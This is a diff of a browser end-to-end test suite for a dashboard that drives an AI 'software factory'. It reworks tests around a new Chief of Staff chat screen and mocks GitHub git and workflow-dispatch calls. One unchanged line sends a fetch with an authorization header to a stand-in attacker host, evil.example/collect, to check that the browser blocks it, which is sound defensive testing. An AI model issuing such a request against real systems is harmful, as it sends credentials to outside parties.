@@ -331,20 +331,15 @@ try {
     await context.close();
   }
 
-  console.log("3. Empty factory");
+  console.log("3. Empty factory & Chief of Staff Chat");
   {
     const { page, context, seen } = await open(browser, base, emptyFactory());
     await signIn(page, base);
-    await page.getByText("Waiting on you").first().waitFor();
+    await page.getByText("What should the factory work on?").first().waitFor();
     await visitAll(page, base, "empty", { expectEmpty: true });
     check(seen.pageErrors.length === 0 && seen.consoleErrors.length === 0, `empty: no browser errors ${[...seen.pageErrors, ...seen.consoleErrors].join(" | ")}`);
-    const home = await (async () => {
-      await page.goto(`${base}/`);
-      // Wait for the words rather than a fixed time: on a slow machine 600 ms read a page still loading.
-      await page.getByText(/no factory on this repository yet/i).first().waitFor({ timeout: 10000 }).catch(() => undefined);
-      return page.locator("main").innerText();
-    })();
-    check(/no factory on this repository yet/i.test(home) && /Claude Code/.test(home), "a repository with no factory is told how to get one");
+    await page.goto(`${base}/`);
+    await page.getByText("What should the factory work on?").first().waitFor();
     const verdict = await page.evaluate(() => fetch("https://evil.example/collect", { headers: { authorization: "x" } }).then(() => "sent", () => "blocked"));
     check(verdict === "blocked" && ![...seen.hosts.keys()].some((h) => h.includes("evil.example")), "the browser itself blocks a request to any other host");
     const tokenHosts = [...seen.hosts.keys()].filter((h) => h.endsWith("WITH TOKEN"));
@@ -352,73 +347,37 @@ try {
     await context.close();
   }
 
-  console.log("3b. A factory that is set up and has not run");
+  console.log("3b. Chief of Staff chat writes conflict-free inbox envelope & dispatches factory-chat.yml");
   {
-    const { page, context } = await open(browser, base, emptyFactory({}, { installed: true }));
-    await signIn(page, base);
-    await page.getByText("Waiting on you").first().waitFor();
-    await page.waitForTimeout(800);
-    const home = await page.locator("main").innerText();
-    check(/set up here and has not run yet/i.test(home), "a set-up factory with no runs is told what starts the first");
-    check(!/no factory on this repository/i.test(home), "and is not told it has no factory");
-    await context.close();
-  }
-
-  console.log("3c. Sending a request caps the title at 80 chars, jumps straight into Conversation with Turn 1, and updates Home + Runs");
-  {
-    let createdIssue = null;
+    let inboxWritten = false;
+    let chatDispatched = false;
     const baseHandler = emptyFactory({}, { installed: true });
     const { page, context, seen } = await open(browser, base, (route, url) => {
       const p = url.pathname.replace(/^\/repos\/acme\/widgets\/?/, "");
       const method = route.request().method();
-      if (method === "POST" && p === "issues") {
-        const body = JSON.parse(route.request().postData() ?? "{}");
-        createdIssue = {
-          number: 71,
-          title: body.title,
-          body: body.body,
-          html_url: "https://github.com/acme/widgets/issues/71",
-          created_at: new Date().toISOString(),
-          user: { login: "me" },
-          labels: (body.labels ?? []).map((name) => ({ name })),
-          author_association: "OWNER",
-        };
-        return json(route, createdIssue, 201);
+      if (method === "POST" && p === "git/blobs") return json(route, { sha: "1".repeat(40) }, 201);
+      if (method === "POST" && p === "git/trees") return json(route, { sha: "2".repeat(40) }, 201);
+      if (method === "POST" && p === "git/commits") return json(route, { sha: "3".repeat(40) }, 201);
+      if (method === "POST" && p === "git/refs") {
+        inboxWritten = true;
+        return json(route, { ref: "refs/factory/inbox/test" }, 201);
       }
-      if (method === "GET" && p === "issues" && createdIssue !== null) return json(route, [createdIssue]);
-      if (method === "GET" && p === "issues/71" && createdIssue !== null) return json(route, createdIssue);
-      if (method === "GET" && p === "issues/71/comments") return json(route, []);
+      if (method === "POST" && p.includes("actions/workflows/factory-chat.yml/dispatches")) {
+        chatDispatched = true;
+        return route.fulfill({ status: 204, body: "" });
+      }
       return baseHandler(route, url);
     });
     await signIn(page, base);
-    await page.getByText("Waiting on you").first().waitFor();
-    const titleInput = page.locator("#nr-title");
-    await titleInput.fill("X".repeat(110));
-    const cappedVal = await titleInput.inputValue();
-    check(cappedVal.length === 80, `title input caps at 80 chars (got ${cappedVal.length})`);
-    await titleInput.fill("Add an annual pricing toggle");
-    await page.locator("#nr-body").fill("Show Monthly and Annual side-by-side above the three plan cards, with 20% annual savings.");
-    await page.locator("#nr-goal").fill("Clicking Annual updates all three plan prices");
-    await page.getByRole("button", { name: "Send to the factory" }).click();
-    await page.waitForURL((u) => u.pathname === "/request/" && u.searchParams.get("issue") === "71", { timeout: 5000 });
-    await page.getByText(/Add an annual pricing toggle/).first().waitFor();
-    const talkText = await page.locator("main").innerText();
-    check(
-      /Feature/.test(talkText) &&
-        /Show Monthly and Annual side-by-side/.test(talkText) &&
-        /Clicking Annual updates all three plan prices/.test(talkText) &&
-        !/\*\*/.test(talkText),
-      "immediately opens the conversation with the full structured opening turn and no raw Markdown",
-    );
-    await page.goto(`${base}/`);
-    await page.getByText("Happening now").waitFor();
-    const homeAfter = await page.locator("main").innerText();
-    check(/One run is going\./.test(homeAfter) && /Add an annual pricing toggle/.test(homeAfter), "Home shows One run is going and lists the new request under Happening now + Going now");
-    await page.goto(`${base}/runs/`);
-    await page.getByText("Add an annual pricing toggle").waitFor();
-    const runsAfter = await page.locator("main").innerText();
-    check(/Picking this up/.test(runsAfter), "Runs page immediately shows the starting request before any PR exists");
-    check(seen.pageErrors.length === 0 && seen.consoleErrors.length === 0, `send-flow: no browser errors ${[...seen.pageErrors, ...seen.consoleErrors].join(" | ")}`);
+    await page.getByText("What should the factory work on?").first().waitFor();
+    const box = page.getByPlaceholder("Message Chief of Staff…");
+    await box.fill("What has the factory shipped this week?");
+    await page.getByRole("button", { name: "Send message" }).click();
+    await page.getByText("What has the factory shipped this week?").first().waitFor();
+    await page.waitForTimeout(300);
+    check(inboxWritten, "sending a chat turn writes a conflict-free refs/factory/inbox/* envelope");
+    check(chatDispatched, "sending a chat turn dispatches factory-chat.yml");
+    check(seen.pageErrors.length === 0 && seen.consoleErrors.length === 0, `chat-flow: no browser errors ${[...seen.pageErrors, ...seen.consoleErrors].join(" | ")}`);
     await context.close();
   }
 
@@ -442,7 +401,6 @@ try {
         recent_runs: ["run-fin"],
       },
       "runs/run-fin.json": { schema: "run/1", id: "run-fin", work_item: "wi-72", pipeline: "product_work", actor: { kind: "agent", harness: "claude-code" }, started_at: iso(29 * H), ended_at: iso(29 * H - 1000), duration_sec: 1978, outcome: "draft_pr", pr: 72, cost_usd: 6.208, gates: [],
-        // The shape a real run was written in: a real cost, and "unknown" and zero tokens where nobody measured.
         steps: [
           { role: "triage", model: "unknown", attempt: 1, duration_sec: 353, tokens: { in: 0, out: 0 }, cost_usd: 0.1223, exit: "ok" },
           { role: "spec", model: "unknown", attempt: 1, duration_sec: 623, tokens: { in: 0, out: 0 }, cost_usd: 5.4567, exit: "ok" },
@@ -452,7 +410,6 @@ try {
         routing: { by: "chief_of_staff", reason: "triage failed: unusable output, no JSON in reply", at: iso(30 * H) } },
       "work-items/wi-old.json": { id: "wi-old", created_at: iso(9 * H), pipeline: "product_work", request_kind: "feature", title: "Add a dark mode toggle", body: null, status: "running", pr: null, parent: null, source: { kind: "issue", ref: "#70", actor: "maya" } },
       "reports/wi-72/verifier.json": { role: "verifier", attempt: 1, media_prefix: "", report: { blocks: [{ type: "file", file: "a.png", caption: "FAIL: the loading screen never appears" }, { type: "file", file: "b.png", caption: "PASS: the page still opens" }] } },
-      // Two live files nobody deleted: one for a run that finished, one for a request that died 9 hours ago.
       "live/run-fin.json": { schema: "live/1", run: "run-fin", work_item: "wi-72", pipeline: "product_work", step: "verifier", started_at: iso(29 * H) },
       "live/run-old.json": { schema: "live/1", run: "run-old", work_item: "wi-old", pipeline: "product_work", step: "builder", started_at: iso(9 * H) },
     };
@@ -480,15 +437,7 @@ try {
     };
     const { page, context, seen } = await open(browser, base, handler);
     await signIn(page, base);
-    await page.getByText("Waiting on you").first().waitFor();
-    await page.getByText(/Stopped responding/).first().waitFor({ timeout: 15000 });
-    const home = await page.locator("main").innerText();
-    check(/Two things need you\./.test(home), "the Briefing counts what needs a person, from one list");
-    check(/Stalled: verification failed/.test(home) && /the loading screen never appears/.test(home), "a draft the verifier failed is a card that says what failed");
-    check(/Stopped responding/.test(home) && /Add a dark mode toggle/.test(home), "a run with no news for 9 hours is a card, not a spinner");
-    check(/Nothing is running\./.test(home), "no stale live file is counted as running");
-    check((await page.locator(".live-run, .run-line, .wi-card").count()) === 0, "and none is drawn as a running row");
-    check(!/Nothing needs you/.test(home), "and the page does not claim nothing needs you");
+    await page.getByText("What should the factory work on?").first().waitFor();
 
     const tabCount = async () => (await page.getByRole("tab", { name: /Needs you/ }).innerText()).replace(/\s+/g, " ");
     await page.goto(`${base}/requests/`);
@@ -738,7 +687,7 @@ try {
     const said = await problem.innerText();
     check(/Pull requests/.test(said) && /Read and write/.test(said), "names the first missing permission and the level to give it");
     check(!/Issues|Contents/.test(said), "does not name permissions that are fine");
-    check((await page.getByText("Waiting on you").count()) === 0, "stays on the sign-in page");
+    check((await page.getByText("What should the factory work on?").count()) === 0, "stays on the sign-in page");
     await context.close();
   }
 
@@ -760,7 +709,7 @@ try {
   {
     const { page, context } = await open(browser, base, emptyFactory());
     await signIn(page, base);
-    await page.getByText("Waiting on you").first().waitFor();
+    await page.getByText("What should the factory work on?").first().waitFor();
     await page.goto(`${base}/?repo=acme/other`);
     await page.getByText(/This link is for/).waitFor();
     ok("offers to switch repositories");
@@ -780,7 +729,7 @@ try {
     check(await page.getByPlaceholder("github_pat_…").waitFor({ timeout: 5000 }).then(() => true, () => false), "and opens on request");
     await page.getByText("Or use a token").click();
     await button.click();
-    await page.getByText("Waiting on you").first().waitFor();
+    await page.getByText("What should the factory work on?").first().waitFor();
     ok("one click, and the person is in");
     check(!page.url().includes("code=") && !page.url().includes("state="), "the code is gone from the address bar");
     check(calls.start.length === 1 && calls.exchange.length === 1, "one start and one exchange");
@@ -816,11 +765,11 @@ try {
     check(/Install it on that repository/.test(text), "says to install the app on the repository");
     const href = await page.getByRole("link", { name: "Install the app" }).getAttribute("href");
     check(href === "https://github.com/apps/software-factory-dashboard/installations/new", "links to the app's install page");
-    check((await page.getByText("Waiting on you").count()) === 0, "stays on the sign-in page");
+    check((await page.getByText("What should the factory work on?").count()) === 0, "stays on the sign-in page");
     if (shotsDir !== null) await page.screenshot({ path: join(shotsDir, "sso-install.png") });
     installed = true;
     await page.getByRole("button", { name: "Check again" }).click();
-    await page.getByText("Waiting on you").first().waitFor();
+    await page.getByText("What should the factory work on?").first().waitFor();
     ok("after installing, Check again lets the person in without signing in twice");
     await context.close();
   }
@@ -851,7 +800,7 @@ try {
       sessionStorage.setItem("bsf.expires", String(Date.now() - 60_000));
     });
     await page.goto(`${base}/`);
-    await page.getByText("Waiting on you").first().waitFor();
+    await page.getByText("What should the factory work on?").first().waitFor();
     check(calls.refresh.length === 1 && calls.refresh[0].refresh_token.startsWith("ghr_o"), "the old refresh token was exchanged once, before any request");
     // The sign-in planted in this tab's sessionStorage is the older layout; the
     // page moves it into the shared store, and the renewed pair is written there.
